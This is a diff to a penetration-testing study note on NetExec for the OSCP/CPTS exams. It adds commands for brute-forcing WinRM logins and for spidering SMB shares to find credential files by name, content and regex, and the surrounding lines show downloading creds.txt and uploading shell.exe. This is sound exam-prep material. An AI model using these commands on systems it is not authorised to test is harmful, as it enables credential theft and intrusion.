@@ -4,6 +4,8 @@ NetExec (`nxc`) tests credentials and enumerates Windows/AD services **across ma
 
 Related: [[enumeration]] (SMB section) · [[credentials]] · [[0.2 breaching]] (spraying) · [[0.3 enumeration]] · [[0.8 lateral_movement]] · [[impacket]]
 
+> **Contents** [[#1. Syntax|§1 Syntax]] · [[#2. Authentication Options|§2 Auth]] · [[#3. Reading the Output|§3 Output]] · [[#4. SMB|§4 SMB]] · [[#5. Other Protocols|§5 Other protocols]] · [[#6. Password Spraying — the Safe Way|§6 Spraying]] · [[#7. Modules|§7 Modules]] · [[#8. Logs & the Results Database|§8 Logs / nxcdb]] · [[#Exam Tips (CPTS / OSCP)|Exam Tips]]
+
 > **📚 Source** — [NetExec wiki](https://www.netexec.wiki/) (every protocol, flag and module). Flags change between versions — check `nxc <protocol> -h`.
 
 > **⚠️ OSCP restrictions (from the official [OSCP+ Exam Guide](https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide))** The guide doesn't name NetExec — what matters is whether a _feature_ hits one of its restrictions:
@@ -61,6 +63,8 @@ nxc smb T --use-kcache                       # Kerberos ticket from KRB5CCNAME
 |`--no-bruteforce`|Pairs line 1 with line 1, line 2 with line 2… (test known `user:pass` pairs)|
 |`--continue-on-success`|Keep going after the first valid login (default: stop per host)|
 
+> **Brute-forcing Windows services:** use `nxc` instead of Hydra for SMB/WinRM: old Hydra fails on SMBv3 (`invalid reply`) and has no WinRM module. `nxc winrm T -u users.txt -p passwords.txt --continue-on-success` → a `(Pwn3d!)` hit = log in with `evil-winrm`.
+
 ---
 
 ## 3. Reading the Output
@@ -113,10 +117,14 @@ nxc smb T -u bob -p 'P@ss' --disks
 ```bash
 nxc smb T -u bob -p 'P@ss' -M spider_plus                          # index every readable file (JSON in ~/.nxc/modules/)
 nxc smb T -u bob -p 'P@ss' -M spider_plus -o DOWNLOAD_FLAG=True    # …and download them
-nxc smb T -u bob -p 'P@ss' --spider Shared --pattern pass,cred,.kdbx  # search one share by name/content pattern
+nxc smb T -u bob -p 'P@ss' --spider Shared --pattern pass,cred,.kdbx  # search one share: file NAMES containing these
+nxc smb T -u bob -p 'P@ss' --spider Shared --content --pattern passw   # …file CONTENTS instead (add --content)
+nxc smb T -u bob -p 'P@ss' --spider Shared --regex '\.(config|ini|ps1)$' # …file names by regex
 nxc smb T -u bob -p 'P@ss' --share Shared --get-file 'notes\creds.txt' creds.txt
 nxc smb T -u bob -p 'P@ss' --share Shared --put-file shell.exe 'shell.exe'
 ```
+
+Share credential hunting (what to search for, MANSPIDER, Snaffler) → [[credentials]] §1 _Network shares_.
 
 ### Command execution (needs `Pwn3d!`)
 
